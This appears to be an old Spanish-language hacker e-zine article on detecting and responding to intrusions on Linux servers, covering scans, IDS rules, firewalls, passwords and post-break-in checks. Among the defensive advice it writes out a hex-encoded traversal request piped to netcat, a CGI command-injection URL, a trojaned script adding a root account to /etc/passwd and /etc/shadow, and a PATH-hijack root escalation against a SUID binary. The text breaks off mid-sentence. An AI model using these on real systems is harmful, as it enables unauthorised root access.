@@ -1,0 +1,694 @@
+JOURNAL: 0ri0n_Team_Venezuela
+TITULO: 4x10: Antes y Despues de una Intrusion • Neperos
+URL: https://www.neperos.com/article/sq28y635dfd7955f
+AUTOR: eZine
+PUBLICADO: 
+
+==============================================================================
+-[ 4x10.txt ]----------------------------------------------------------------
+-[ Antes y Despues de una Intrusion ]---------------------------[ |balrog| ]-
+-----------------------------------------------------[ balrog@undersec.com ]-
+
+  Empezaremos primero en el antes de la incursion al sistema:
+
+  Lo primero que tenemos que saber es que antes de que una persona intente
+  entrar a un sistema, previamente a ese paso, tiene que hacer sus
+  correspondientes escaneos (tanto de CGIs o de puertos), es bueno tener
+  siempre corriendo algun logueador o IDS que te registre esos escaneos que
+  se produzcan en tu sistema.
+
+  El escaneo de CGIs lo puedes ver en el fichero de LOGs del apache (o el
+  correspondiente servidor web que tengas instalado), no estaria de mas que
+  tuvieras algun programita que te filtrara y los visualizara en pantalla
+  para echar mano a ese log cuando sea necesario y sin tener que ir a
+  contrarreloj poniendo sentencias de UNIX. Tambien puedes colocar un IDS
+  para que detecte escaneos de CGI en hexadecimal (ahora esta muy de moda),
+  ya que para el servidor web es exactamente igual poner "../.." que
+  "..%c0%af..", ya es conocido los famosos fallos de unicode de windows y
+  su 'famoso" ISS.
+
+  Pondremos un ejemplo de programa para pasar las sentencias de texto
+  plano a texto hexadecimal:
+
+
+hardcoding.c (Ver en el la seccion de Software, 4x14.txt)
+
+
+  Bien, con este codigo fuente podemos pasarle cualquier texto para que lo
+  pase a hexadecimal, el programa generaria una salida de la siguiente
+  forma:
+
+# ./h ../../../index.html
+GET %2e%2e%2f%2e%2e%2f%2e%2e%2f%69%6e%64%65%78%2e%68%74%6d%6c HTTP/1.0
+
+  Para utilizarlo, yo lo ejecuto de la siguiente forma:
+
+# ./h index.shtml | netcat 192.168.0.3 80
+
+  Como supondreis la ip esa es una maquina local mia que tiene apache y
+  tiene un index.shtml y efectivamente funciona perfectamente, me da la
+  salida del shtml en pantalla :))
+
+  El escaneo de puertos se puede realizar de varias formas, la mas
+  importante es las que dejan pocos logs en el sistema y esas se realizan
+  de forma stealth, tambien se pueden hacer normales (tcp scan), pero el
+  atacante que quiere ser lo mas silencioso lo hara de forma stealth. Otra
+  de las formas que se utilizan y son las mas efectivas para esconderse, son
+  los escaneos distribuidos. Unas cuantas maquinas que tienen un servidor
+  corriendo en ellas y el atacante que es el cliente hace la peticion de
+  escaneo y automaticamente las maquinas con el servidor distribuido
+  instalado, reciben la peticion de escaneo de una IP y se efectua el
+  escaneo. Es interesante esta forma de escanear, ya que a parte de escanear
+  maquinas o rangos muy rapidamente, haces que el administrador que esta
+  viendo los logs se vuelva "loco". Para esta forma de escaneo no hay
+  remedio, sino aguantar y ver si despues de los escaneos alguna maquina
+  intenta hacer pruebas con los puertos que anteriormente se escanearon
+  distribuidamente.
+
+  Un ejemplo de las formas anteriormente son las siguientes, utilizaremos
+  el nmap (de fyodor) como escaneador y el Genesis (de doing) como
+  escaneador distribuido, empezemos:
+
+# nmap -sS -p1-65535 192.168.0.2
+Starting nmap V. 2.54BETA1 by fyodor@insecure.org ( www.insecure.org/nmap/ )
+Interesting ports on cartman (192.168.0.2):
+(The 1517 ports scanned but not shown below are in state: closed)
+Port       State       Service
+21/tcp     open        ftp
+22/tcp     open        ssh
+25/tcp     open        smtp
+53/tcp     open        domain
+80/tcp     open        http
+110/tcp    open        pop-3
+111/tcp    open        sunrpc
+713/tcp    open        unknown
+
+Nmap run completed -- 1 IP address (1 host up) scanned in 3 seconds
+
+  Bueno, esto seria la salida del escaneo con nmap, para el que ejecuta el
+  nmap solo ve el resultado final, pero no ve realmente como trabaja, veamos
+  que nos dice el snort de todo esto ;)
+
+[**] spp_portscan: portscan status from 192.168.0.2: 1 connections across
+                   1 hosts:
+TCP(65535), UDP(0) STEALTH [**]
+
+  Como vemos, el snort nos dice que se ha hecho un escaneo de 65535 puertos
+  de forma STEALTH y sabemos quien fue, aunque esta vez fui yo a mi propia
+  maquina jejeje.
+
+  Si lo hicieramos de forma normal, el snort nos diria lo siguiente:
+
+[**] spp_portscan: portscan status from 192.168.0.2: 1 connections across
+                   1 hosts:
+TCP(1), UDP(0)
+
+  Para hacer las pruebas con un escaneador distribuido utilice el Genesis
+  y la respuesta fue la misma pero mas rapida, solo utilice dos maquinas
+  locales para escanear mi maquina, pero los resultados fueron los mismos.
+
+  Explicare el funcionamiento de un escaneador distribuido, la sintaxis
+  para escanear es la misma que un nmap, pero con una pequeña diferencia,
+  previamente tienes que cargar en las maquinas que van hacer de "servidor"
+  para el escaneador cliente, su demonio, que sera el que este escuchando el
+  "paquete" que le haga funcionar, en ese paquete vendra la IP o grupo de
+  IPs que tiene que escanear, y cuando la reciba el server, se pondran a
+  escanear y le mostraran los resultados al cliente, es bastante interesante
+  este tema, sobre todo si quieres escanear rangos de host muy extensos :)
+
+  La forma normal le puede detectar cualquier logueador normal que haya en
+  el sistema (tipo tcpdump, hasta el mismo syslog...), si no lo hubiera,
+  se aconseja instalar uno.
+
+  La forma stealth implementa otra forma de escaneo, que engaña al sistema
+  y no se loguea sino tienes un programa especial para ese tipo de escaneos.
+  Precisamente lo que hace la maquina atacante es enviar un SYN a la maquina
+  atacada y cuando la maquina va a contestar con un ACK automaticamente la
+  maquina atacante le hace un RST y no llega el ACK. Para evitar esto es
+  interesante instalar un IDS (Intrusion Detection System), puede bajarse uno
+  de www.lids.org o www.snort.org. El IDS es un programa de monitorizacion y
+  limitacion de recursos de la maquina que puede instalarse como parche
+  (lids + openwall) o sin parche para el kernel (snort) y todo lo que se
+  monitoriza sale impreso en el syslog. En mi opinion los IDS que se instalan
+  como parches del kernel no tienen mi total confianza ... no me gusta jugar
+  con modulos que otras personas que no sean los desarrolladores del kernel
+  hagan, puede pasar de todo y de hecho puedo constatar que pasa, todavia
+  recuerdo mi primer kernel panic con el LIDS .... yo me decanto mas por el
+  IDS como demonio corriendo en el sistema, en este caso el snort que me da
+  la informacion que yo necesito y no tengo que recompilar kernel ni nada.
+
+  Despues de los correspondientes escaneos, lo que normalmente se suele
+  hacer, es pillar las versiones de los correspondientes SERVICIOS y CGIs que
+  tengan instalados en el sistema. Este punto es delicado por parte del que lo
+  hace, ya que de alguna forma, tiene que hacer una conexion TCP (o http) para
+  ver que version de servicios tienes... En este punto, es cuando el syslog
+  (o el correspondiente IDS) se va a poner a registrar sucesivos entradas a
+  los diferentes puertos. Una salida del syslog de un intento de intrusion a
+  un determinado puerto (nosotros pondremos el puerto 25), seria:
+
+Apr 16 11:54:23 sistema sendmail[9000]: NOQUEUE: Null connection from
+nombre_sistema.org [ip_sistema]
+
+  Si se utilizara un IDS la salida en el syslog seria mas "grafica" tipo:
+
+Apr 16 11:54:23 snort[6000]: INTENTO DE XPLOIT /BIN/SH EN 110 de [ip_atacante]
+
+  Como vemos, es mucho mas facil de entender lo que esta intentando hacer el
+  atacante en el puerto 110, posiblemente haya intentado poner /bin/sh en el
+  USER o en el PASS a ver si tragaba (pobre infeliz ...)
+
+  Para la prueba no tan "grafica" utilice el NetCat para conseguir la
+  informacion del servicio SENDMAIL y como vemos en el syslog, se registra
+  el intento al puerto que se ha efectuado por el atacante, lo de
+  "NOQUEUE: Null ..." significa que el atacante ha abierto el puerto y no ha
+  enviado ninguna informacion a el. Si puede ser, tener un programa
+  logueador que no sea el syslog, ya que el syslog es muy general y no
+  estariamos totalmente informados de lo que ha ocurrido, porque peticiones
+  al puerto 25 de una maquina que sea servidor de correo pueden ser multitud
+  de ellas... hay programas que recogen los logs y los dividen en otros
+  ficheros poniendo lo que no es normal que ocurra en ellos, asi podemos
+  facilitarnos toda estas entradas que no deben ser normales, asi siempre
+  miraremos lo que ocurre y no nos gusta un pelo.
+
+  Un ejemplo de regla en el fichero de configuracion del snort es la
+  siguiente:
+
+alert udp $EXTERNAL_NET any -> $HOME_NET 53 (msg:"EXPLOIT BIND Tsig Overflow
+Attempt"; content:"|80 00 07 00 00 00 00 00 01 3F 00 01 02|/bin/sh";)
+
+  Esta bastante claro, no? y es bastante intuitivo crear nuestras propias
+  reglas y optimizarlo para que trabaje perfectamente, hay que preveer todo,
+  ya que si en algun "paquete" que te envie alguien, contiene lo que tu le
+  pasas por el "content", seguramente te de una falsa alarma ;)
+
+  NOTA IMPORTANTE: Porque haya un intento de acceso a un puerto, no
+                   significa necesariamente que sea para hacer alguna
+                   trastada, esta nota la pongo para los ADMINISTRADORES
+                   paranoicos que cuando ven un intento de acceso a uno de
+                   sus puertos...  se vuelven locos, histericos y lo unico
+                   que hacen es llamar a quien no tienen que llamar en ese
+                   momento... Se tome una tila si es uno de ellos. Se
+                   aconseja a los administradores de sistemas, que los
+                   servicios que no utilicen, los cierren en el fichero
+                   inetd.conf que se localiza en el directorio /etc y sino
+                   fueran servicios de inetd.conf que los metan en un
+                   firewall o a veces maten procesos inecesarios que abren
+                   puertos al exterior que no utilizamos para nada y que
+                   pueden ser un grave problema para el sistema, por ejemplo
+                   si en un servidor no utilizamos una impresora y el
+                   servidor no es de impresion, para que queremos tener el
+                   servicio lpd ...
+
+  Tambien un consejo es poner ciertas reglas en los ficheros host.allow y
+  host.deny si en realidad el acceso a esa maquina va a ser por gente de la
+  empresa que se sabe en todo momento con que proveedores entran a Internet.
+  Tambien se puede utilizar varios tipos de logueadores que no sean el syslog
+  en si, como puede ser el ippl, icmplogd, portsentry o el mismo y famoso
+  tcpdump. Por ejemplo, si tus empleados utilizan el proveedor XXX, que en
+  el host.deny se deniegue todos los proveedores menos los que utilizan tus
+  empleados y que en el host.allow se de acceso a tu servidor al proveedor
+  que utilizan tus empleados.
+
+  Cuando se meta una regla en el ipchains (si es el programa de firewall que
+  utiliza), se recomienda que primero se deniegue todo y despues se le de
+  acceso a las maquinas que quieres que entren a su sistema. Si utilizara
+  otro tipo de firewall que no fuera el maravilloso ipchains de linux (se
+  nota que me gusta ...), pues entonces tendra que meter las reglas tal y
+  como le he dicho pero de la forma que le indique las instrucciones del
+  firewall que tenga instalado en su sistema.
+
+  Ej. De una regla que lo deniega todo y solo deja abierto el 23,22,25 y 110
+  para entrada:
+
+  ipchains -P input -j DENY
+  ipchains -I input -j ACCEPT -d 0.0.0.0/0 23 -p tcp
+  ipchains -I input -j ACCEPT -d 0.0.0.0/0 22 -p tcp
+  ipchains -I input -j ACCEPT -d 0.0.0.0/0 25 -p tcp
+  ipchains -I input -j ACCEPT -d 0.0.0.0/0 110 -p tcp
+
+
+  Ej. De una regla denegando el acceso al puerto 23:
+
+  ipchains -I input -j DENY -d 0.0.0.0/0 23 -p tcp
+
+  Esta claro que segun tenga el administrador de retorcida la cabeza, sera
+  el exito o el fracaso de que su sistema sea seguro. Yo profiero un
+  sistema totalmente chapado y dejando solo entrar a la gente que nos
+  interesa, por ejemplo ... si sabes que en tu sistema tienes una plantilla
+  que todos los que tienen acceso remoto al puerto de telnet entran desde su
+  casa y con una conexion de un proveedor español y ves en el syslog (ids, o
+  logger que tenga instalado) que se esta intentando entrar desde una
+  direccion japonesa o similar y tu no has dado conexion remota al puerto
+  telnet a una direccion japonesa, automaticamente el administrador no
+  deberia pensarselo nada... se le mete una regla de firewall que ninguna
+  direccion japonesa pueda entrar remotamente al puerto telnet, asi evitas
+  problemas y trabajo.
+
+  Yo he llegado a ver administradores tan paranoicos que sus sistemas han
+  sido totalmente un caos para los que han intentado entrar al sistema,
+  cosas como poner nombres de host a las maquinas deducibles no es lo mas
+  recomendable, por ejemplo... un router que tenga de nombre de host
+  router.dominio.es no es precisamente de un administrador inteligente, ni
+  tampoco sqlserver.dominio.es ... Hay que saber realizar la topologia de
+  red bien, colocando nombres de las maquinas sin referirse a esos nombres
+  tan deducibles que lo unico que hacen es dar mucha informacion al posible
+  atacante. Por ejemplo... a mi me gusta poner nombres de personajes
+  comicos, en este caso shoutpark, al router le puse cheff, y a las demas
+  maquinas con los nombres de los personajillos estos tan maleducados
+  jejejeje. Otra de las cosas que se pueden hacer y que he visto aplicarlo
+  a algun administrador es realizar reglas de firewall que permitan
+  conexiones a un puerto especifico, al de telnet por ejemplo, y que mire la
+  IP que ha hecho la peticion, si la peticion la hizo una IP permitida, se
+  da el acceso remoto al servicio telnet a esa IP, sino es una IP permitida,
+  se le loguea y se le envia un mensaje diciendole "Esta IP no esta
+  autorizada, si sigue intentandolo tendremos que emplear la fuerza judicial,
+  gracias.", Asi seguro que el tio que lo haya probado, no le da muchas mas
+  ganas de tocar tu maquina ;-)
+
+  Importantisimo tiene que ser, que lo primero que se haga es cerrar el
+  firewall por completo y abrir lo que quieres tener abierto a los de
+  Internet, nunca hacerlo al reves, que es como lo hacen la mayoria de
+  administradores y despues tienen serios problemas. La mayoria de empleados
+  utilizan programas para poder salir y compartir recursos en Internet que
+  utilizan para comunicarse, si se configura bien un firewall esos empleados
+  estaran quejandose cada dos por tres porque no les va el programa este o
+  aquello, una solucion buena seria coger empleado por empleado y hablar con
+  el para ver que utiliza y ver que posibles puertos deberias dejar sin
+  denegar en el firewall, otra y es la que mas me gusta a mi, es hacer de
+  BOFH (Bastard Operator From Hell), tu cierras todo y si se quejan que
+  vayan hablar contigo ;-), otra cosa importante es denegar los puertos
+  de salida desde tu maquina hacia fuera, por si se hicieran alguna
+  maquina de tu red, para que no puedan abrir puertos libremente con shell
+  bindeadas .... Cuando mas "nazi" seas administrando, mejor ira tu red.
+
+  Por ejemplo, si tenemos un sistema con el puerto 80 abierto solo y el
+  firewall filtrando todas las conexiones de entrada, y en el puerto 80
+  (el de web) encontramos un CGI que nos permite ejecutar codigo albitrario,
+  podriamos conseguir abrirnos una xterm en nuestra maquina y ya tendriamos
+  shell de la maquina en nuestra maquina :)), si has configurado el firewall
+  para que deniegue la salida al puerto 6000, esa xterm se quedaria dentro y
+  no saldria nunca, asi solucionamos el problema, ya sea el puerto 6000 o
+  otro.
+
+  Lo que significa la linea de ipchains que he puesto anteriormente es
+  lo siguiente (se puede sacar informacion haciendo man ipchains o
+  ipchains -h):
+
+  -I -> Inserta una regla
+        input -> una regla de entrada, tambien existe output, forward...
+  -j -> indicas que quieres hacer con la regla si denegarla (DENY),
+        aceptarla (ACCEPT) ...
+  -d -> indicas el destino
+  -p -> indicas el protocolo
+
+  Se recomienda tambien a que si no tiene ninguna aplicacion que requiera
+  ciertos ICMP, los deniegue para evitar o por lo menos minimizar ataques
+  externos basandose en pings masivos. Uno de los directorios en linux que
+  son muy importantes e interesantes de leerse la documentacion es el
+  "/proc", desde el se pueden hacer varias cosas sin tener que meterse a
+  mirar desde un ipchains o algun otro firewall. Esto no para un ataque muy
+  grande, pero minimiza el esfuerzo del servidor. Otra cosa que hay que
+  cuidar es la dificultad de elegir los password para el sistema. Los mejores
+  password son los que no tienen nada referido a la persona que utiliza el
+  sistema, password con letras y numeros son los que mas cuestan averiguar.
+  Si el servidor toca datos muy importantes y no quieres adiergarte en que
+  un usuario del sistema pueda poner un password facil, puedes seguir tres
+  metodos:
+
+  1.- Pasar un crackeador de password en tu sistema para ver si son fiables
+      los password de tus usuarios, seria una buena idea.
+
+  2.- Otra buena idea seria poner los password el administrador del sistema,
+      password aleatorios con algun programa, es mas dificil de averiguar
+      pero si el usuario es una persona descuidada, puede llegar a dejar el
+      password por algun papel y otra persona malintencionada conseguirlo
+      para su beneficio.
+
+  3.- Otra buena idea seria, darle al usuario X caracteres para elegir, por
+      ejemplo 6 caracteres y luego el administrador poner los restantes, asi
+      con esos 3 caracteres jugar con mayusculas, simbolos y numeros, no es
+      muy bueno el resultado porque pueden aparecer password con apellido de
+      un tio y 3 caracteres y un crackeador de password puede averiguarlo
+      facilmente, pero es mejor que encontrar un password siendo igual que
+      el login.
+
+  4.- La forma con la que los genero yo, es aleatoriamente, al principio me
+      cuesta aprenderlos pero al final ya los tengo en la cabeza y son muy
+      complicados de averiguar.
+
+  En las cuatro propuestas se tiene que concienciar al usuario que utilice
+  el sistema, que los passwords tienen que ser faciles para ellos pero
+  dificiles para otros usuarios y que en ningun momento pueden pasar un
+  password a una persona que pueda comprometer el sistema. Yo les digo
+  exactamente "tu password es como tu polla, si se la das a otro, que haces
+  tu, tocarte el ano?" :P
+
+  El tema de denegar ICMP es importante, esta claro que todos los ICMP no
+  deberian denegarse o por lo menos a todas las maquinas no, se debe de
+  hacer una politica de filtraje de los ICMP existentes para tener el maximo
+  rendimiento en tu red y que no se colapse por ICMP inutiles que no sirven
+  para nada. Al comercial de la planta X no le interesa que el ordenador que
+  utilizan los tecnicos para salir a Internet este DOWN y le lleguen ICMP, en
+  esos casos, la red o el ordenador del comercial deberia denegar los ICMP
+  que le lleguen de la maquinas de los tecnicos. Y asi con los diferentes
+  protocolos, sobre todo si hay Windows por la red, que suelen pasar por la
+  red muchos paquetes ARP y NETBIOS que no nos importa a las demas maquinas.
+
+  Crear politicas de filtraje tales como... si recibes 5 ICMP echo en un
+  determinado tiempo cierre la entrada de ICMP a la IP que lo esta enviando,
+  seria buena idea. Tambien decir que los tracerouter para la gente de fuera,
+  deberian estar denegados, para que en ningun momento puedan sacar
+  informacion de tu red, sabiendo por que routers pasan los paquetes que
+  esta enviando el atacante y las maquinas que puedan tener una relacion de
+  confianza con la maquina atacada.
+
+  Para la generacion de password se puede realizar cambios en los programas
+  de generacion de password e identificacion en el sistema, como cambiar la
+  funcion crypt en los ejecutables login, adduser y algunos otros, por otra
+  funcion crypt personal (por ejemplo, combinar la de linux y freebsd).
+  Utilizando las famosas DES o MD5 siempre pueden reventar el password, si
+  utilizas unas funciones que no conozcan los que intentan reventar el
+  password, lo mas probable (casi el 100% de los casos) no podran conseguir
+  nada.
+
+  Actuando como un BOFH, como los comandos ping, tracerouter, gdb...  son
+  comandos con un fin administrativo, los empleados no deberian utilizarlo
+  para nada y deberian denegarse a todos los usuarios que no sean
+  administradores en el sistema.
+
+  Ahora que ya hemos visto casi todo lo relacionado con los ataques por
+  puertos TCP, pasaremos a ver los problemas que pueden surgir con
+  determinados CGIs que se instalan por defecto en el sistema. Cuando
+  corres un servidor apache tienes que tener en cuenta algunas cosas muy
+  importantes, la primera y fundamental es arrancar el servidor de apache
+  como un usuario que no sea root. Como se hace eso? , Pues hay un comando
+  que pone en marcha el apache con usuario nobody, ese comando es el
+  apachectl y lo que hace es hacer un correr el apache y hacer un su a
+  nobody, asi cualquier problema que ocurra en el apache, se haria con los
+  privilegios de nobody y no habria muchos problemas en el sistema. Si
+  arrancas el apache con "apache start" se cargaria como root y no es
+  recomendable. Asi un CGIs es menos comprometedor en el sistema que si el
+  apache corriera como root. Trabajar con chroot para que ningun CGI pueda
+  ir mas atras que la raiz del chroot, seria buena idea. Normalmente los CGIs
+  no trabajan con una raiz predefinida por el administrador, entonces
+  cualquier cgi que pueda tirar para atras del directorio cgi-bin, puede
+  visualizar ficheros comprometedores. Entonces, la cosa queda en:
+
+  1.- Correr apache (o el servidor web que tenga instalado) con el comando
+      apachectl para que el usuario que pudieran conseguir fuera NOBODY.
+
+  2.- Borrar los CGIs que no sean necesarios o que sean lo que te instala la
+      instalacion por defecto del apache y que puedan comprometer el sistema.
+
+  3.- Reexaminacion de los CGIs instalados en el sistema para encontrar
+      posibles variables que puedan saltar a un fichero cualquiera del
+      sistema.
+
+  4.- Quitar de los CGIs que puedan pasarle a variables metacaracteres para
+      evitar poder ejecutar codigo albitrario en el apache de tipo:
+
+  http://www.dominio.com/cgi.cgi?var=tepeto&|/usr/bin/xterm|&var2=hola2
+
+   5.- Recomendable poner un chroot a los CGI para que actuen solo dentro
+       del directorio CGI-BIN si puede ser posible. O que el mismo apache
+       este en un chroot.
+
+  Tengo que aclarar que normalmente el apache ya crea su chroot. Un chroot
+  no te soluciona la vida, solo es un escollo mas para el atacante. Un
+  chroot es para que el programa crea que el directorio raiz de todo el
+  sistema es otro que nosotros hayamos elegido, es como una carcel, pero
+  para que funcione perfectamente tiene que configurarse perfectamente.
+
+  Otro de los servidores que han tenido muchos problemas ha sido el BIND
+  (el servidor de nombres de dominio), han salido ultimamente fallos muy
+  gordos que comprometian el sistema, con ataques DoS (Denegacion de
+  Servicio), conseguir shell remotamente con el UID del usuario que
+  corre el DNS (normalmente root)...   A todo ello, se recomienda que
+  se tenga lo mas actualizado posible el servidor de nombres del sistema.
+  Servicios como el ftp y sendmail son una fuente grande de problemas
+  siempre, son raros no tener mas de un fallo por cada uno de estos
+  servicios con lo que se recomienda estar al loro e intentar actualizarse
+  para no quedarse viejo en estos servicios.
+
+  Tambien esta el conocido QPOP, este servicio se esta convirtiendo poco a
+  poco en un sendmail, todas sus versiones vienen con algun fallo que pueda
+  comprometer el sistema.
+
+  En general, que lo que quiero dejar claro con todo esto que he dicho es
+  que la gente tiene que intentar actualizarse lo mas pronto posible,
+  leerse bien la documentacion, leerse bien los ficheros de configuracion
+  (que casi nadie lo hace) y cuando uno crea que el sistema esta preparado
+  y es la hora de pasar las maquinas a produccion, pues se pasan, mientras
+  hayan posibles fallos o escapes en alguna configuracion mejor no pasar
+  a produccion.
+
+  Para tener un sistema totalmente asegurado tienes que conocerlo 100% y
+  eso no se consigue solo instalando el sistema operativo y sus
+  servicios... sino mirando de arriba a bajo todo el sistema, borrando
+  servicios innecesarios, ficheros, haciendo politica de usuarios y
+  permisos ...
+
+  NOTA: Todo este tipo de escaneos se pueden hacer mediante una pasarela que
+        no sea la propia maquina del atacante, eso significa que perdemos un
+        poco la pista de por donde puede venir exactamente el ataque... Pero
+        bueno... esto solo lo hacen los que de verdad saben que es peligroso
+        entrar a un sistema con su propia ip, digamos que pocos. De todas
+        formas para conseguir entrar a un sistema con otra IP son los
+        conocidos SOCKS4 y SOCKS5, tambien los wingates... Todos estos
+        servicios si estan mal configurados se pueden aprovechar para pasar
+        por ellos, si el administrador los configure bien, ninguno de fuera
+        podria utilizarlos para sus ataques a otras maquinas.
+
+
+  Despues de la intrusion:
+
+  Despues de que una persona haya entrado al sistema, ya se tiene que
+  actuar sin cometer ningun fallo, sin dejarlo pasar en el tiempo y sobre
+  todo lo mas rapido posible y en conjunto. Cuando una persona esta dentro
+  de una maquina, puede ser que sea porque alguno de los empleados le ha
+  dado una cuenta, o porque a conseguido sacar un fallo en el sistema que le
+  ha dado algun privilegio en el sistema (hasta que sea muy pequeño el
+  privilegio). Un administrador podria hacer lo siguiente:
+
+  1.- Apagaria el sistema.
+  2.- Quitaria el cable que tiene conectado a Internet.
+  3.- Estudiarias lo que hace el individuo en tu sistema para saber por donde
+      a entrado...
+
+  La mayoria de administradores (para mi punto de vista, los cazurros), lo
+  que hacen es apagar el sistema o cortar la linea para que no sigan
+  haciendo nada, en el caso de un administrador BOFH, lo que haria es
+  investigar como trabajaria el individuo en el sistema, mirando y
+  monitorizando todo lo que hace para actuar rapido y limpiamente, de esa
+  forma se puede averiguar fallos en el sistema, ves por donde ha entrado,
+  que ha utilizado...  Este tema puede ser bastante largo, hay mucha
+  diferencia de opiniones y cada uno ve de distintos ojos la forma de
+  actuar, conque ya esta dicho todo sobre este tema.
+
+  Se puede tambien realizar unos sistemas virtuales, en el que haya una
+  maquina backup con menos informacion que la maquina original y hacer
+  una caida limpia sin que el atacante se de cuenta que la maquina ha
+  caido a cosa hecha, cuando intente entrar otra vez, estara en la maquina
+  virtual y podra jugar todo lo que quiera, siendo monitorizado y viendo lo
+  que hace y como ha entrado, es un poco mas costoso economicamente, pero
+  es muy factible.
+
+  Normalmente las intenciones de un atacante son:
+
+  1.- ls
+  2.- cd /etc
+  3.- vi passwd o vi shadow
+  4.- voy a ver si puedo petar algo localmente...
+  ...
+
+  En ese momento es cuando el administrador tiene que empezar a trabajar
+  lo mas rapidamente posible y averiguar que esta haciendo, se pueden
+  utilizar muchas herramientas, una de ellas es el ttysnoop que te da
+  control total sobre la consola ttypX que le ha abierto el sistema al
+  atacante, es bastante interesante pero tambien puede ser un riesgo añadido,
+  tener cargado un programa en medio que se ejecute cada vez que una persona
+  haga "telnet" a tu maquina.
+
+  De una intrusion se aprende como tratar otra intrusion, la mayoria de
+  dirigentes cuando el administrador le comenta que le han entrado en el
+  sistema y le han pillado X ficheros importantes o han borrado material
+  importante, inmediatamente el jefe se dirige al administrador no con muy
+  buenos ojos y seguramente sea su posible despido. Hay que concienciar al
+  administrador como al jefe (dirigente), de que una intrusion no es algo
+  que no se pueda producir ni corregir, es muy dificil tener un sistema 100%
+  asegurado, ya que la informatica evoluciona en un tiempo record y los
+  fallos de seguridad en programas son cada vez mas abundantes, nunca se
+  esta seguro como diria un buen BOFH.
+
+  A partir de que uno haya entrado al sistema, entonces es cuando empieza
+  el verdadero trabajo. Dare unos pasos fundamentales para intentar pillar
+  pistas sobre que ha podido hacer:
+
+  1.- Lo primero es mirar en los logs del sistema todo intento de intrusion
+      desde fuera y que se haya hecho efectivo. Buscar posibles fallos en
+      los servicios,  buffer overflow... Aqui es donde entra la habilidad
+      del administrador, si hizo algo de lo que puse anteriormente (como
+      loguear en otros ficheros que no sepa el intruso que existen), etc ...
+      tambien es importante que desconfie totalmente de todos los usuarios...
+      el atacante no necesariamente entrara con un usuario que se cree el, lo
+      hara con algun usuario del sistema y porque sea tu mejor amigo no
+      tienes que dejar de desconfiar, lo mas probable este en el sistema
+      con una cuenta que confies en ella, hay que ser paranoico en este tema,
+      ningun usuario es fiable en un sistema mientras se compruebe lo
+      contrario.
+
+  2.- Ahora lo que tiene que hacer es mirar todos los ficheros que esten con
+      el flags SUID, para ver si el intruso ha puesto algun fichero shell con
+      derechos de root para que pueda ejecutar cualquier usuario.
+
+      Despues de ver los ficheros SUID y comprobar que no hay ninguno que
+      puedan utilizar para conseguir mayores privilegios en el sistema.
+
+  3.- Miraremos el fichero de grupos (/etc/group), fichero de password
+      (/etc/passwd o /etc/shadow) o fichero de demonios (/etc/inetd.conf).
+
+  4.- Comprobaremos si existe alguna entrada en esos ficheros, que tenga
+      indicios de backdoor o troyano.
+
+  5.- Miraremos en los ficheros de grupo y password para ver si hay entradas
+      de usuarios que no hayamos dado nosotros y tengan UID y GUID 0 o 131072
+      (EN LINUX) O 65536 (en solaris o similar), por suerte existe parche para
+      esto, si lo tienes instalado no tendras problemas con estas dos UID
+      conflictivas.
+
+  6.- El fichero inetd.conf es un fichero mas delicado, en el tendremos que
+      verificar que los programas que se cargan no son troyanos. Mirar bien,
+      ya que un usuario malintencionado podria cambiar el fichero que carga
+      el demonio por un shell script para que pareciera que ejecuta el
+      demonio y en realidad ejecutara otra cosa. Por ejemplo: Miramos en el
+      fichero inetd.conf y vemos:
+
+Finger stream tcpnowait root /usr/sbin/finger finger
+  Y despues viendo el fichero finger que esta en /usr/sbin vemos que
+  contiene lo siguiente:
+
+#!bin/sh
+echo "victima:x:0:0:root:/root:/bin/bash" >> /etc/passwd
+echo "victima:lAn./.FrtLvIA:11088:0:99999:7:::" >> /etc/shadow
+
+  O cualquier otra cosa que pueda comprometer el sistema y sea mas ingenioso
+  que esto como puede ser un script en perl que abra un puerto y en ese
+  puerto cuando haya una conexion, haya una shell.
+
+  Una de las cosas que hay que tener cuidado con este tema es mirar el PATH
+  del sistema, un individuo puede colocar un directorio por delante del PATH
+  que hayan otro tipo de ficheros que le interese que ejecute el root como
+  puede ser ls (troyanizados), login (troyanizado) .....  uno de los que
+  mas me llamo la atencion fue el del comando "get_it" de la Corel Linux, el
+  programa lo que hacia primero era un comando "cp", digamos que copiaban
+  unas cosas a una ruta determinada por ellos, pero no se dieron cuenta de
+  que si ponian el programa una ejecucion cp y no una "/bin/cp"
+  (especificando la ruta), un usuario malintencionado podia añadir al PATH
+  del sistema la ruta de otro directorio que contenia un cp que modificaba
+  por ejemplo el passwd o el shadow. El problema viene en que el fichero
+  get_it tenia privilegios de root y era un fichero SUID y efectuaba
+  operaciones como super usuario.
+
+  Cualquiera que se fuera a las X y ejecutara el fichero "get_it" con el PATH
+  modificado a su gusto y el fichero CP creado por el y que estuviera en el
+  PATH, lo que hacia el get_it era ejecutar el fichero propio del atacante
+  y eso con derechos de root por ser fichero SUID. Por ejemplo:
+
+  Creas un fichero que se llame "cp" en "/home/user" y dentro del
+  fichero pones:
+
+  #!bin/sh
+  echo "victima:x:0:0:root:/root:/bin/bash" >> /etc/passwd
+  echo "victima::11088:0:99999:7:::" >> /etc/shadow
+
+  Ahora coges y pones "export PATH=/home/user" y cuando ejecutes "get_it"
+  automaticamente ejecutara el fichero cp que esta en la ruta PATH, que
+  es el que has creado tu, como el fichero "get_it" es de root y tiene
+  SUID para que cualquier usuario tome los privilegios de root, pues
+  entonces sobrescribe los ficheros passwd y shadow y consigues una
+  maravillosa shell con UID 0, digamos que ya eres super usuario del
+  sistema.
+
+  8.- Ver las entradas de ficheros por ftp, de donde han podido llegar, esto
+      se puede ver en el fichero /var/log/xferlog aunque segun el sistema
+      operativo que utilices, puede que este situado en otro sitio. Ver el
+      fichero de log del apache o el servicio web que este ejecutando
+      para ver posibles intentos de CGI, ASP, PHP...  este tema tambien
+      es delicado ya que la gente por lo menos en NT deja los ficheros por
+      defecto del servidor web que tienen (el ISS 4.0 o 5.0), ficheros como
+      el codebrws.asp, showcode...  son ficheros de ejemplos que casi ningun
+      administrador borra de su sistema. Esos ficheros pueden visualizar
+      cualquier fichero del sistema y son altamente peligrosos.
+
+  9. - Examinar los ficheros de arranque para comprobar que no han colocado
+       ninguna linea que pueda avisar a los intrusos (por si tienen IP
+       dinamica) de que ip tiene en ese momento que arranco. Posibles envios
+       de mail para enviar ficheros que le interese al intruso...
+       Reexaminacion de los ficheros historicos del sistema, tanto de los
+       usuarios que han podido ser atacados, como el.bash.history del sistema
+       que se situa en el raiz. Ejecutar el comando "last" para ver los
+       ultimos accesos al sistemas y de donde lo hicieron. Mirar todos los
